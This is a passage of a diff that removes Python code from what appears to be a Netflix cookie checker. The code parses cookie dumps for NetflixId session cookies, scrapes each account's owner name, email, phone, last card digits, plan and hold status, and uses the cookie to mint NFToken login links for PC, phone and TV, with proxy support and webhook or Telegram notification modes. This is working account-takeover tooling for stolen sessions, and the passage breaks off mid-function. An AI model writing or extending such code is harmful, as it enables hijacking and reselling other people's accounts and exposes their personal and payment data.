-            if is_netflix_cookie_entry(domain, name):
-                cookies[name] = value
-    return cookies
-
-def extract_netflix_cookie_text_from_raw(raw_text):
-    bundles = build_cookie_bundles_from_entries(extract_raw_cookie_entries(raw_text))
-    if not bundles:
-        return ""
-    return bundles[0]["netscape_text"]
-
-def extract_netflix_cookie_bundles(content):
-    for extractor in (extract_json_cookie_entries, extract_netscape_cookie_entries, extract_raw_cookie_entries):
-        bundles = build_cookie_bundles_from_entries(extractor(content))
-        if bundles:
-            return bundles
-    return []
-
-def extract_netflix_cookie_text(content):
-    bundles = extract_netflix_cookie_bundles(content)
-    if not bundles:
-        return ""
-    return bundles[0]["netscape_text"]
-
-def _decode_unicode_escape(match):
-    try:
-        return chr(int(match.group(1), 16))
-    except Exception:
-        return match.group(0)
-
-def _decode_hex_escape(match):
-    try:
-        return chr(int(match.group(1), 16))
-    except Exception:
-        return match.group(0)
-
-def decode_netflix_value(value):
-    if value is None:
-        return None
-    cleaned = html.unescape(str(value))
-    replacements = {
-        "\\x20": " ",
-        "\\u00A0": " ",
-        "\\u00a0": " ",
-        "&nbsp;": " ",
-        "u00A0": " ",
-    }
-    for source, target in replacements.items():
-        cleaned = cleaned.replace(source, target)
-    cleaned = cleaned.replace("\\/", "/").replace('\\"', '"').replace("\\n", " ").replace("\\t", " ")
-    for _ in range(3):
-        previous = cleaned
-        cleaned = re.sub(r"\\u([0-9a-fA-F]{4})", _decode_unicode_escape, cleaned)
-        cleaned = re.sub(r"\\x([0-9a-fA-F]{2})", _decode_hex_escape, cleaned)
-        cleaned = re.sub(r"(?<!\\)\bu([0-9a-fA-F]{4})(?![0-9a-fA-F])", _decode_unicode_escape, cleaned)
-        cleaned = cleaned.replace("\\\\", "\\")
-        if cleaned == previous:
-            break
-    cleaned = re.sub(r"(?<=[A-Za-z])\s+(?=[^\x00-\x7F])", "", cleaned)
-    cleaned = re.sub(r"\s+", " ", cleaned).strip()
-    return cleaned or None
-
-def extract_first_match(response_text, patterns, flags=0):
-    for pattern in patterns:
-        match = re.search(pattern, response_text, flags)
-        if match:
-            return decode_netflix_value(match.group(1))
-    return None
-
-def parse_boolean_value(value):
-    if isinstance(value, bool):
-        return value
-    if isinstance(value, (int, float)) and not isinstance(value, bool):
-        if value == 1:
-            return True
-        if value == 0:
-            return False
-        return None
-    if isinstance(value, dict):
-        for key in (
-            "value",
-            "isUserOnHold",
-            "holdStatus",
-            "isOnHold",
-            "pastDue",
-            "isPastDue",
-            "isVerified",
-            "verified",
-        ):
-            if key in value:
-                parsed = parse_boolean_value(value.get(key))
-                if parsed is not None:
-                    return parsed
-        return None
-    cleaned = decode_netflix_value(value)
-    if cleaned is None:
-        return None
-    lowered = str(cleaned).strip().lower()
-    truthy = {"true", "yes", "1", "on"}
-    falsy = {"false", "no", "0", "off"}
-    if lowered in truthy:
-        return True
-    if lowered in falsy:
-        return False
-    return None
-
-def format_boolean_label(value):
-    parsed = parse_boolean_value(value)
-    if parsed is True:
-        return "Yes"
-    if parsed is False:
-        return "No"
-    return None
-
-def extract_bool_value(response_text, patterns):
-    value = extract_first_match(response_text, patterns, re.IGNORECASE)
-    if value is None:
-        return None
-    parsed = format_boolean_label(value)
-    if parsed is not None:
-        return parsed
-    return value
-
-def extract_profile_names(response_text):
-    names = []
-    for pattern in [
-        r'"profileName"\s*:\s*"([^"]+)"',
-        r'"profileName"\s*:\s*\{\s*"fieldType"\s*:\s*"String"\s*,\s*"value"\s*:\s*"([^"]+)"',
-    ]:
-        for found in re.findall(pattern, response_text, re.DOTALL):
-            decoded = decode_netflix_value(found)
-            if decoded and decoded not in names:
-                names.append(decoded)
-    for match in re.finditer(r'"__typename"\s*:\s*"Profile"', response_text):
-        snippet = response_text[match.start():match.start() + 1200]
-        name_match = re.search(r'"name"\s*:\s*"([^"]+)"', snippet)
-        if name_match:
-            decoded = decode_netflix_value(name_match.group(1))
-            if decoded and decoded not in names:
-                names.append(decoded)
-    if not names:
-        return None
-    return ", ".join(names)
-
-def merge_info(primary, fallback):
-    merged = dict(fallback or {})
-    for key, value in (primary or {}).items():
-        if value not in (None, "", [], {}):
-            merged[key] = value
-    return merged
-
-def has_complete_account_info(info):
-    if not info:
-        return False
-    required_fields = (
-        "countryOfSignup",
-        "membershipStatus",
-        "localizedPlanName",
-        "maxStreams",
-        "videoQuality",
-    )
-    return all(info.get(field) and info.get(field) != "null" for field in required_fields)
-
-def extract_info_from_graphql_payload(response_text):
-    try:
-        payload = json.loads(response_text)
-    except Exception:
-        return {}
-    if not isinstance(payload, dict):
-        return {}
-    data = payload.get("data")
-    if not isinstance(data, dict):
-        return {}
-    growth_account = data.get("growthAccount") or {}
-    current_profile = data.get("currentProfile") or {}
-    current_plan = ((growth_account.get("currentPlan") or {}).get("plan") or {})
-    next_plan = ((growth_account.get("nextPlan") or {}).get("plan") or {})
-    next_billing = growth_account.get("nextBillingDate") or {}
-    hold_meta = growth_account.get("growthHoldMetadata") or {}
-    local_phone = growth_account.get("growthLocalizablePhoneNumber") or {}
-    raw_phone = local_phone.get("rawPhoneNumber") or {}
-    payment_methods = growth_account.get("growthPaymentMethods") or []
-    payment_method = payment_methods[0] if payment_methods and isinstance(payment_methods[0], dict) else {}
-    payment_logo = (payment_method.get("paymentOptionLogo") or {}).get("paymentOptionLogo")
-    payment_typename = str(payment_method.get("__typename") or "")
-    payment_display_text = decode_netflix_value(payment_method.get("displayText"))
-    profiles = growth_account.get("profiles") or []
-    phone_digits = None
-    phone_verified_graphql = None
-    phone_country_code = None
-    if isinstance(raw_phone, dict):
-        phone_digits_obj = raw_phone.get("phoneNumberDigits") or {}
-        phone_digits = phone_digits_obj.get("value") if isinstance(phone_digits_obj, dict) else raw_phone.get("phoneNumberDigits")
-        phone_verified_graphql = raw_phone.get("isVerified")
-        phone_country_code = raw_phone.get("countryCode")
-    else:
-        phone_digits = raw_phone
-    def _growth_email(profile_obj):
-        if not isinstance(profile_obj, dict):
-            return None, None
-        growth_email = profile_obj.get("growthEmail") or {}
-        email_obj = growth_email.get("email") or {}
-        email_value = email_obj.get("value") if isinstance(email_obj, dict) else None
-        return email_value, growth_email.get("isVerified")
-    email_value, email_verified = _growth_email(current_profile)
-    if not email_value:
-        for profile in profiles:
-            email_value, email_verified = _growth_email(profile)
-            if email_value:
-                break
-    profile_names = []
-    for profile in profiles:
-        if isinstance(profile, dict):
-            name = decode_netflix_value(profile.get("name"))
-            if name and name not in profile_names:
-                profile_names.append(name)
-    feature_types = []
-    for plan_obj in (current_plan, next_plan):
-        for feature in (plan_obj.get("availableFeatures") or []):
-            if isinstance(feature, dict) and feature.get("type"):
-                feature_types.append(str(feature["type"]).upper())
-    def _first_boolean_label(*candidates):
-        for candidate in candidates:
-            labeled = format_boolean_label(candidate)
-            if labeled is not None:
-                return labeled
-        return None
-    def _extract_price_value(plan_obj):
-        if not isinstance(plan_obj, dict):
-            return None
-        direct_candidates = [
-            plan_obj.get("priceDisplay"),
-            plan_obj.get("displayPrice"),
-            plan_obj.get("formattedPrice"),
-            plan_obj.get("formattedPlanPrice"),
-            plan_obj.get("planPriceDisplay"),
-        ]
-        for candidate in direct_candidates:
-            decoded = decode_netflix_value(candidate)
-            if decoded:
-                return decoded
-        price_obj = plan_obj.get("price")
-        if isinstance(price_obj, dict):
-            for key in ("displayValue", "formatted", "formattedPrice", "displayPrice", "value", "amountDisplay"):
-                decoded = decode_netflix_value(price_obj.get(key))
-                if decoded:
-                    return decoded
-        return None
-    hold_status = _first_boolean_label(
-        hold_meta.get("isUserOnHold") if isinstance(hold_meta, dict) else hold_meta,
-        hold_meta.get("holdStatus") if isinstance(hold_meta, dict) else None,
-        hold_meta.get("isOnHold") if isinstance(hold_meta, dict) else None,
-        hold_meta.get("pastDue") if isinstance(hold_meta, dict) else None,
-        growth_account.get("isUserOnHold"),
-        growth_account.get("holdStatus"),
-        growth_account.get("isOnHold"),
-        growth_account.get("pastDue"),
-        growth_account.get("isPastDue"),
-    )
-    info = {
-        "accountOwnerName": decode_netflix_value(current_profile.get("name")),
-        "email": decode_netflix_value(email_value),
-        "countryOfSignup": decode_netflix_value(((growth_account.get("countryOfSignUp") or {}).get("code"))),
-        "memberSince": decode_netflix_value(growth_account.get("memberSince")),
-        "nextBillingDate": decode_netflix_value(next_billing.get("localDate") or next_billing.get("date")),
-        "userGuid": decode_netflix_value(growth_account.get("ownerGuid") or current_profile.get("guid")),
-        "showExtraMemberSection": "Yes" if "EXTRA_MEMBER" in feature_types else "No" if feature_types else None,
-        "membershipStatus": decode_netflix_value(growth_account.get("membershipStatus")),
-        "localizedPlanName": decode_netflix_value(current_plan.get("name") or next_plan.get("name")),
-        "planPrice": _extract_price_value(current_plan) or _extract_price_value(next_plan),
-        "paymentMethodType": decode_netflix_value(payment_logo or growth_account.get("payer")),
-        "maskedCard": None,
-        "phoneNumber": normalize_phone_number(phone_digits, phone_country_code),
-        "videoQuality": decode_netflix_value(current_plan.get("videoQuality")),
-        "holdStatus": hold_status,
-        "emailVerified": format_boolean_label(email_verified),
-        "phoneVerified": format_boolean_label(phone_verified_graphql),
-        "profiles": ", ".join(profile_names) if profile_names else None,
-    }
-    if "Card" in payment_typename:
-        info["paymentMethodType"] = "CC"
-        if payment_display_text:
-            if re.fullmatch(r"\d{4}", payment_display_text):
-                info["maskedCard"] = payment_display_text
-            else:
-                info["maskedCard"] = payment_display_text
-    elif payment_display_text and payment_logo is None and not re.fullmatch(r"\d{4}", payment_display_text):
-        info["paymentMethodType"] = info["paymentMethodType"] or payment_display_text
-    if not info["paymentMethodType"] and payment_methods:
-        if "Card" in payment_typename:
-            info["paymentMethodType"] = "CC"
-    return {key: value for key, value in info.items() if value not in (None, "", [], {})}
-
-def extract_info(response_text):
-    graphql_info = extract_info_from_graphql_payload(response_text)
-    extra_member_account_patterns = (
-        r"assinante\s+extra\s+no\s+plano\s+de\s+outra\s+pessoa",
-        r"suscriptor\s+extra\s+en\s+el\s+plan\s+de\s+otra\s+persona",
-        r"extra\s+on\s+someone.?else.?s\s+plan",
-        r"abbonato\s+extra\s+sul\s+piano\s+di\s+un.?altra\s+persona",
-        r"abonn[ée]\s+suppl[ée]mentaire\s+sur\s+le\s+forfait\s+de\s+quelqu.?un\s+d.?autre",
-        r"ekstra\s+uye\s+bir\s+baskasinin\s+planinda",
-    )
-    extra_member_by_response_text = any(
-        re.search(pattern, response_text, re.IGNORECASE)
-        for pattern in extra_member_account_patterns
-    )
-    if has_complete_account_info(graphql_info):
-        extracted = dict(graphql_info)
-    else:
-        extracted = {
-            "accountOwnerName": extract_first_match(
-                response_text,
-                [
-                    r'userInfo"\s*:\s*\{\s*"name"\s*:\s*"([^"]+)"',
-                    r'"accountOwnerName"\s*:\s*"([^"]+)"',
-                    r'"name"\s*:\s*\{\s*"fieldType"\s*:\s*"String"\s*,\s*"value"\s*:\s*"([^"]+)"',
-                    r'"firstName"\s*:\s*"([^"]+)"',
-                ],
-            ),
-            "email": extract_first_match(
-                response_text,
-                [
-                    r'"emailAddress"\s*:\s*"([^"]+)"',
-                    r'"email"\s*:\s*"([^"]+)"',
-                    r'"emailAddress"\s*:\s*"([^"]+)"',
-                    r'"loginId"\s*:\s*"([^"]+)"',
-                ],
-            ),
-            "countryOfSignup": extract_first_match(
-                response_text,
-                [
-                    r'"currentCountry"\s*:\s*"([^"]+)"',
-                    r'"countryOfSignup":\s*"([^"]+)"',
-                ],
-            ),
-            "memberSince": extract_first_match(response_text, [r'"memberSince":\s*"([^"]+)"']),
-            "nextBillingDate": extract_first_match(
-                response_text,
-                [
-                    r'"GrowthNextBillingDate"\s*,\s*"date"\s*:\s*"([^"T]+)T',
-                    r'"nextBillingDate"\s*:\s*"([^"]+)"',
-                    r'"nextBilling"\s*:\s*\{\s*"fieldType"\s*:\s*"String"\s*,\s*"value"\s*:\s*"([^"]+)"',
-                ],
-            ),
-            "userGuid": extract_first_match(response_text, [r'"userGuid":\s*"([^"]+)"']),
-            "showExtraMemberSection": extract_bool_value(
-                response_text,
-                [
-                    r'"showExtraMemberSection":\s*\{\s*"fieldType":\s*"Boolean",\s*"value":\s*(true|false)',
-                    r'"showExtraMemberSection"\s*:\s*(true|false)',
-                ],
-            ),
-            "membershipStatus": extract_first_match(response_text, [r'"membershipStatus":\s*"([^"]+)"']),
-            "maxStreams": extract_first_match(
-                response_text,
-                [
-                    r'maxStreams\":\{\"fieldType\":\"Numeric\",\"value\":([^,]+),',
-                    r'"maxStreams"\s*:\s*"?([^",}]+)"?',
-                ],
-            ),
-            "localizedPlanName": extract_first_match(
-                response_text,
-                [
-                    r'"MemberPlan"\s*,\s*"fields"\s*:\s*\{\s*"localizedPlanName"\s*:\s*\{\s*"fieldType"\s*:\s*"String"\s*,\s*"value"\s*:\s*"([^"]+)"',
-                    r'localizedPlanName\":\{\"fieldType\":\"String\",\"value\":\"([^"]+)"',
-                    r'"currentPlan"\s*:\s*\{[\s\S]*?"plan"\s*:\s*\{[\s\S]*?"name"\s*:\s*"([^"]+)"',
-                    r'"nextPlan"\s*:\s*\{[\s\S]*?"plan"\s*:\s*\{[\s\S]*?"name"\s*:\s*"([^"]+)"',
-                    r'"localizedPlanName"\s*:\s*"([^"]+)"',
-                    r'"planName"\s*:\s*"([^"]+)"',
-                ],
-            ),
-            "planPrice": extract_first_match(
-                response_text,
-                [
-                    r'"formattedPlanPrice"\s*:\s*"([^"]+)"',
-                    r'"formattedPrice"\s*:\s*"([^"]+)"',
-                    r'"planPriceDisplay"\s*:\s*"([^"]+)"',
-                    r'"displayPrice"\s*:\s*"([^"]+)"',
-                    r'"planPrice"\s*:\s*\{[\s\S]*?"value"\s*:\s*"([^"]+)"',
-                    r'"planPrice"[^}]+"value":"([^"]+)"',
-                    r'planPrice[^}]+value[^}]+"([^"]+)"',
-                    r'"price"\s*:\s*\{\s*"fieldType"\s*:\s*"String"\s*,\s*"value"\s*:\s*"([^"]+)"',
-                    r'"planPrice"\s*:\s*"([^"]+)"',
-                ],
-            ),
-            "paymentMethodExists": extract_bool_value(
-                response_text,
-                [
-                    r'"paymentMethodExists":\s*\{\s*"fieldType":\s*"Boolean",\s*"value":\s*(true|false)',
-                    r'"paymentMethodExists"\s*:\s*(true|false)',
-                ],
-            ),
-            "paymentMethodType": extract_first_match(
-                response_text,
-                [
-                    r'"paymentMethod"\s*:\s*\{\s*"fieldType"\s*:\s*"String"\s*,\s*"value"\s*:\s*"([^"]+)"',
-                    r'"paymentMethod"\s*:\s*"([^"]+)"',
-                    r'"paymentType"\s*:\s*"([^"]+)"',
-                    r'"paymentMethodType"\s*:\s*"([^"]+)"',
-                ],
-            ),
-            "maskedCard": extract_first_match(
-                response_text,
-                [
-                    r'"__typename"\s*:\s*"GrowthCardPaymentMethod"[\s\S]*?"displayText"\s*:\s*"([^"]+)"',
-                    r'"paymentCardDisplayString"\s*:\s*"([^"]+)"',
-                    r'"paymentMethodLast4"\s*:\s*"([^"]+)"',
-                    r'"paymentMethodLastFour"\s*:\s*"([^"]+)"',
-                    r'"lastFour"\s*:\s*"([^"]+)"',
-                    r'"creditCardLast4"\s*:\s*"([^"]+)"',
-                    r'"creditCardEndingDigits"\s*:\s*"([^"]+)"',
-                    r'"paymentMethodDescription"\s*:\s*"([^"]+)"',
-                    r'"maskedCard"\s*:\s*"([^"]+)"',
-                    r'"cardNumber"\s*:\s*"([^"]+)"',
-                ],
-            ),
-            "phoneNumber": extract_first_match(
-                response_text,
-                [
-                    r'"phoneNumberDigits"\s*:\s*\{[\s\S]*?"value"\s*:\s*"([^"]+)"',
-                    r'"phoneNumber"\s*:\s*"([^"]+)"',
-                    r'"mobilePhone"\s*:\s*"([^"]+)"',
-                ],
-            ),
-            "phoneVerified": extract_bool_value(
-                response_text,
-                [
-                    r'"phoneVerified"\s*:\s*(true|false)',
-                    r'"isPhoneVerified"\s*:\s*(true|false)',
-                ],
-            ),
-            "videoQuality": extract_first_match(
-                response_text,
-                [
-                    r'videoQuality"\s*:\s*\{\s*"fieldType"\s*:\s*"String"\s*,\s*"value"\s*:\s*"([^"]+)"',
-                    r'"videoQuality"\s*:\s*"([^"]+)"',
-                    r'"quality"\s*:\s*"([^"]+)"',
-                ],
-            ),
-            "holdStatus": extract_bool_value(
-                response_text,
-                [
-                    r'"holdStatus"\s*:\s*(true|false)',
-                    r'"holdStatus"\s*:\s*\{\s*"fieldType"\s*:\s*"Boolean"\s*,\s*"value"\s*:\s*(true|false)',
-                    r'"isUserOnHold"\s*:\s*(true|false)',
-                    r'"isUserOnHold"\s*:\s*\{\s*"fieldType"\s*:\s*"Boolean"\s*,\s*"value"\s*:\s*(true|false)',
-                    r'"isOnHold"\s*:\s*(true|false)',
-                    r'"pastDue"\s*:\s*(true|false)',
-                    r'"isPastDue"\s*:\s*(true|false)',
-                ],
-            ),
-            "emailVerified": extract_bool_value(
-                response_text,
-                [
-                    r'"emailVerified"\s*:\s*(true|false)',
-                    r'"isEmailVerified"\s*:\s*(true|false)',
-                    r'"emailAddressVerified"\s*:\s*(true|false)',
-                    r'"contactEmailVerified"\s*:\s*(true|false)',
-                ],
-            ),
-            "profiles": extract_profile_names(response_text),
-        }
-        extracted = merge_info(graphql_info, extracted)
-    extracted.setdefault("paymentMethodType", None)
-    extracted.setdefault("paymentMethodExists", None)
-    extracted.setdefault("maskedCard", None)
-    extracted.setdefault("holdStatus", None)
-    extracted.setdefault("emailVerified", None)
-    extracted.setdefault("phoneNumber", None)
-    extracted.setdefault("countryOfSignup", None)
-    extracted.setdefault("membershipStatus", None)
-    extracted.setdefault("localizedPlanName", None)
-    if extra_member_by_response_text:
-        extracted["isExtraMemberAccount"] = "Yes"
-    extracted["localizedPlanName"] = (
-        extracted["localizedPlanName"].replace("miembro u00A0extra", "(Extra Member)")
-        if extracted["localizedPlanName"]
-        else None
-    )
-    if not extracted["paymentMethodType"]:
-        extracted["paymentMethodType"] = extracted["paymentMethodExists"]
-    if extracted["maskedCard"] and re.fullmatch(r"\d{4}", extracted["maskedCard"]):
-        if extracted.get("paymentMethodType") in {None, "", "Yes"}:
-            extracted["paymentMethodType"] = "CC"
-    if extracted["holdStatus"] is None:
-        membership_status_key = normalize_plan_key(extracted.get("membershipStatus"))
-        if membership_status_key == "current_member":
-            extracted["holdStatus"] = "No"
-        elif any(token in membership_status_key for token in ("hold", "past_due", "payment_retry", "paused", "suspend")):
-            extracted["holdStatus"] = "Yes"
-    if extracted["emailVerified"] is None and extracted.get("email"):
-        extracted["emailVerified"] = "Yes"
-    phone_number = extracted.get("phoneNumber")
-    extracted["phoneDisplay"] = normalize_phone_number(phone_number, extracted.get("countryOfSignup"))
-    profiles = extracted.get("profiles")
-    if profiles:
-        profile_count = len([name for name in profiles.split(", ") if name])
-        extracted["profileCount"] = profile_count
-        extracted["profilesDisplay"] = profiles
-    else:
-        extracted["profileCount"] = None
-        extracted["profilesDisplay"] = None
-    return extracted
-
-def normalize_plan_key(plan_name):
-    if not plan_name:
-        return "unknown"
-    simplified = unicodedata.normalize("NFKD", plan_name)
-    simplified = "".join(ch for ch in simplified if not unicodedata.combining(ch))
-    normalized = re.sub(r"[^\w]+", "_", simplified.lower(), flags=re.UNICODE).strip("_")
-    return normalized or "unknown"
-
-def format_plan_label(plan_key):
-    if not plan_key:
-        return "Unknown"
-    label = plan_key.replace("_", " ").strip()
-    return label.title() if label else "Unknown"
-
-def _int_or_none(value):
-    cleaned = decode_netflix_value(value)
-    if cleaned is None:
-        return None
-    try:
-        return int(str(cleaned).strip())
-    except Exception:
-        match = re.search(r"\d+", str(cleaned))
-        if match:
-            try:
-                return int(match.group(0))
-            except Exception:
-                return None
-        return None
-
-def derive_plan_info(info, is_subscribed):
-    raw_plan = decode_netflix_value(info.get("localizedPlanName"))
-    raw_quality = decode_netflix_value(info.get("videoQuality"))
-    streams = _int_or_none(info.get("maxStreams"))
-    if not is_subscribed and not raw_plan:
-        return "free", "Free"
-    normalized = normalize_plan_key(raw_plan) if raw_plan else ""
-    plan_aliases = {
-        "premium": {
-            "premium",
-            "premium_extra_member",
-            "extra_member_premium",
-            "cao_cap",
-            "cao_cap_plan",
-            "cao_c_ap",
-            "cao_c_p",
-            "caocap",
-            "高級",
-            "高級方案",
-            "高级",
-            "高級方案_額外成員",
-            "高级_额外成员",
-            "ozel",
-            "المميزة",
-            "พรีเมียม",
-            "พร_เม_ยม",
-            "프리미엄",
-            "프리미엄",
-            "プレミアム",
-            "פרימיום",
-            "πριμιουμ",
-            "premium_plan",
-        },
-        "standard_with_ads": {
-            "standard_with_ads",
-            "standardwithads",
-            "estandar_con_anuncios",
-            "estandarconanuncios",
-            "padrao_com_anuncios",
-            "padrao_com_publicidade",
-            "padrao_com_anuncios",
-            "광고형_스탠다드",
-            "광고형_스탠다드",
-            "광고형_표준",
-            "standard_with_adverts",
-            "standard_avec_pub",
-            "standard_avec_publicite",
-            "standard_con_pubblicita",
-            "standard_abo_mit_werbung",
-            "الخطة_القياسية_مع_اعلانات",
-            "standardowy_z_reklamami",
-            "τυπικο_με_διαφημισεις",
-            "standaard_met_reclame",
-            "standaard_met_advertenties",
-            "広告付きスタンダード",
-            "附广告标准",
-            "附廣告標準",
-        },
-        "standard": {
-            "standard",
-            "estandar",
-            "est_andar",
-            "estandar_plan",
-            "標準方案",
-            "标准",
-            "標準方案_額外成員",
-            "标准_额外成员",
-            "standardowy",
-            "padrao",
-            "standart",
-            "standar",
-            "tieuchuan",
-            "tieu_chuan",
-            "標準",
-            "มาตรฐาน",
-            "스탠다드",
-            "스탠다드",
-            "スタンダード",
-            "τυπικο",
-            "standardni",
-            "standaard",
-            "القياسية",
-            "סטנדרטית",
-            "norma",
-        },
-        "basic": {
-            "basic",
-            "basic_with_ads",
-            "basico",
-            "dasar",
-            "dasar_paket",
-            "basico_con_anuncios",
-            "basique",
-            "basis",
-            "βασικο",
-            "基本",
-            "基本方案",
-            "베이직",
-            "ベーシック",
-            "temel",
-            "พื้นฐาน",
-            "พ_นฐาน",
-            "podstawowy",
-            "الاساسية",
-            "בסיסית",
-            "osnovni",
-            "alap",
-            "dasar",
-            "base",
-            "essentiel",
-            "asas",
-            "co_ban",
-            "basico_com_anuncios",
-            "basico_com_publicidade",
-        },
-        "mobile": {
-            "ponsel",
-            "mobile",
-            "seluler",
-            "movil",
-            "มือถือ",
-            "모바일",
-            "モバイル",
-        },
-    }
-    for canonical, aliases in plan_aliases.items():
-        if normalized in aliases:
-            return canonical, get_canonical_output_label(canonical)
-    if streams is not None:
-        quality_norm = normalize_plan_key(raw_quality) if raw_quality else ""
-        if streams >= 4 or quality_norm in {"uhd", "ultra_hd", "4k"}:
-            return "premium", "Premium"
-        if streams >= 2 or quality_norm in {"hd", "full_hd"}:
-            return "standard", "Standard"
-        if streams == 1:
-            if normalized in {"ponsel", "mobile"}:
-                return "mobile", "Mobile"
-            return "basic", "Basic"
-    if raw_plan:
-        return normalize_plan_key(raw_plan), raw_plan
-    if not is_subscribed:
-        return "free", "Free"
-    return "unknown", "Unknown"
-
-def is_extra_member_account(info):
-    if not isinstance(info, dict):
-        return False
-    explicit_flag = decode_netflix_value(info.get("isExtraMemberAccount"))
-    if explicit_flag:
-        lowered_flag = explicit_flag.strip().lower()
-        if lowered_flag in {"yes", "true", "1"}:
-            return True
-        if lowered_flag in {"no", "false", "0"}:
-            return False
-    localized_plan = decode_netflix_value(info.get("localizedPlanName")) or ""
-    membership_status = decode_netflix_value(info.get("membershipStatus")) or ""
-    candidates = [localized_plan, membership_status]
-    markers_text = (
-        "extra member",
-        "miembro extra",
-        "suscriptor extra",
-        "suscriptor adicional",
-        "membro extra",
-        "assinante extra",
-        "abbonato extra",
-        "abonne supplementaire",
-        "abonné supplémentaire",
-        "abonent extra",
-        "abonado extra",
-        "ekstra uye",
-        "ekstra üye",
-        "extra abonnee",
-        "extra abonent",
-        "membro extra",
-        "membre supplementaire",
-        "membre supplémentaire",
-        "额外成员",
-        "額外成員",
-        "추가 회원",
-        "추가회원",
-    )
-    markers_normalized = (
-        "extra_member",
-        "miembro_extra",
-        "suscriptor_extra",
-        "suscriptor_adicional",
-        "abonado_extra",
-        "membro_extra",
-        "assinante_extra",
-        "abbonato_extra",
-        "abonne_supplementaire",
-        "abonent_extra",
-        "ekstra_uye",
-        "extra_abonnee",
-        "membre_supplementaire",
-        "额外成员",
-        "額外成員",
-        "추가_회원",
-        "추가회원",
-    )
-    for value in candidates:
-        if not value:
-            continue
-        lowered = value.lower()
-        normalized = normalize_plan_key(value)
-        normalized_spaced = normalized.replace("_", " ")
-        if any(marker in lowered for marker in markers_text):
-            return True
-        if any(marker in normalized for marker in markers_normalized):
-            return True
-        if "extra member" in normalized_spaced:
-            return True
-    return False
-
-def is_subscribed_account(info):
-    status = normalize_plan_key((info or {}).get("membershipStatus"))
-    if status == "current_member":
-        return True
-    return is_extra_member_account(info)
-
-def is_on_hold_account(info):
-    hold_value = format_boolean_label((info or {}).get("holdStatus"))
-    if hold_value is not None:
-        return hold_value == "Yes"
-    membership_status = normalize_plan_key((info or {}).get("membershipStatus"))
-    return any(
-        token in membership_status
-        for token in ("hold", "past_due", "payment_retry", "paused", "suspend")
-    )
-
-def derive_output_plan_bucket(info, is_subscribed):
-    plan_key, plan_name = derive_plan_info(info, is_subscribed)
-    folder_label = get_canonical_output_label(plan_key)
-    display_label = plan_name or folder_label
-    if is_subscribed and is_extra_member_account(info):
-        extra_plan_key = "extra_member_premium"
-        extra_label = get_canonical_output_label(extra_plan_key)
-        if extra_label == "Unknown":
-            extra_label = f"{folder_label} (Extra Member)"
-        return extra_plan_key, extra_label, extra_label
-    return plan_key, folder_label, display_label
-
-def generate_unknown_guid():
-    return f"unknown{random.randint(10000000, 99999999)}"
-
-def create_nftoken(cookie_dict, attempts=1):
-    netflix_id = decode_netflix_value(cookie_dict.get("NetflixId"))
-    if not netflix_id:
-        return None, "Missing required cookies for NFToken"
-    headers = dict(NFTOKEN_HEADERS)
-    headers["Cookie"] = f"NetflixId={netflix_id}"
-    try:
-        attempts = max(1, int(attempts))
-    except Exception:
-        attempts = 1
-    last_error = "NFToken API error"
-    for _ in range(attempts):
-        try:
-            response = requests.get(
-                NFTOKEN_API_URL,
-                params=NFTOKEN_QUERY_PARAMS,
-                headers=headers,
-                timeout=30,
-                verify=False,
-            )
-            if response.status_code != 200:
-                if response.status_code == 403:
-                    last_error = "403"
-                elif response.status_code == 429:
-                    last_error = "429"
-                else:
-                    last_error = "NFToken API error"
-                continue
-            data = response.json()
-            token_data = (
-                (((data.get("value") or {}).get("account") or {}).get("token") or {}).get("default")
-                or {}
-            )
-            token = decode_netflix_value(token_data.get("token"))
-            expires = token_data.get("expires")
-            if token:
-                return {
-                    "token": token,
-                    "expires_at_utc": get_nftoken_expiry_utc(expires),
-                }, None
-            last_error = "Token missing in response"
-        except requests.exceptions.Timeout:
-            last_error = "timeout"
-        except requests.exceptions.ProxyError:
-            last_error = "proxy error"
-        except requests.exceptions.RequestException:
-            last_error = "NFToken API error"
-        except Exception:
-            last_error = "NFToken API error"
-    return None, last_error
-
-def get_nftoken_mode(config):
-    raw_value = config.get("nftoken", False)
-    if isinstance(raw_value, bool):
-        return "both" if raw_value else "false"
-    raw_mode = str(raw_value).strip().lower()
-    if raw_mode in {"false", "off", "none", "disabled", "disable", "0"}:
-        return "false"
-    if raw_mode in {"pc", "desktop", "computer"}:
-        return "pc"
-    if raw_mode in {"mobile", "phone"}:
-        return "mobile"
-    if raw_mode in {"both", "all", "true", "on", "1"}:
-        return "both"
-    return "both"
-
-def get_add_emojis_mode(config):
-    raw_value = (config or {}).get("add_emojis", "webhook")
-    if isinstance(raw_value, bool):
-        return "both" if raw_value else "false"
-    raw_mode = str(raw_value).strip().lower()
-    if raw_mode in {"false", "off", "none", "disabled", "disable", "0", "no"}:
-        return "false"
-    if raw_mode in {"txt", "file", "output"}:
-        return "txt"
-    if raw_mode in {"webhook", "notify", "notification", "telegram", "tg"}:
-        return "webhook"
-    if raw_mode in {"both", "all", "true", "on", "1"}:
-        return "both"
-    return "webhook"
-
-def should_add_emojis(config, target):
-    mode = get_add_emojis_mode(config)
-    normalized_target = str(target or "").strip().lower()
-    if normalized_target == "txt":
-        return mode in {"txt", "both"}
-    if normalized_target in {"webhook", "notifications", "notify", "telegram"}:
-        return mode in {"webhook", "both"}
-    return False
-
-def build_nftoken_links(token, mode):
-    normalized_token = decode_netflix_value(token)
-    normalized_mode = str(mode or "false").strip().lower()
-    if not normalized_token or normalized_mode == "false":
-        return []
-    if normalized_mode == "pc":
-        return [("🖥️ PC Login", f"https://netflix.com/?nftoken={normalized_token}")]
-    if normalized_mode == "mobile":
-        return [("📱 Phone Login", f"https://netflix.com/unsupported?nftoken={normalized_token}")]
-    return [
-        ("📱 Phone Login", f"https://netflix.com/unsupported?nftoken={normalized_token}"),
-        ("🖥️ PC Login", f"https://netflix.com/login?nftoken={normalized_token}"),
-        ("📺 TV Login", f"https://netflix.com/tv8?nftoken={normalized_token}"),
-    ]
-
-def get_nftoken_expiry_utc(expires=None):
-    normalized = decode_netflix_value(expires)
-    if isinstance(normalized, str):
-        normalized = normalized.strip()
-        if normalized.isdigit():
-            try:
-                normalized = int(normalized)
-            except Exception:
-                normalized = None
-    if isinstance(normalized, (int, float)):
-        try:
-            timestamp = int(normalized)
-            if len(str(abs(timestamp))) == 13:
-                timestamp //= 1000
-            return datetime.fromtimestamp(timestamp, tz=timezone.utc).strftime("%Y-%m-%d %H:%M:%S UTC")
-        except Exception:
-            pass
-    return (datetime.utcnow() + timedelta(hours=1)).strftime("%Y-%m-%d %H:%M:%S UTC")
-
-def get_nftoken_expiry_unix(expires_at_utc):
-    cleaned = decode_netflix_value(expires_at_utc)
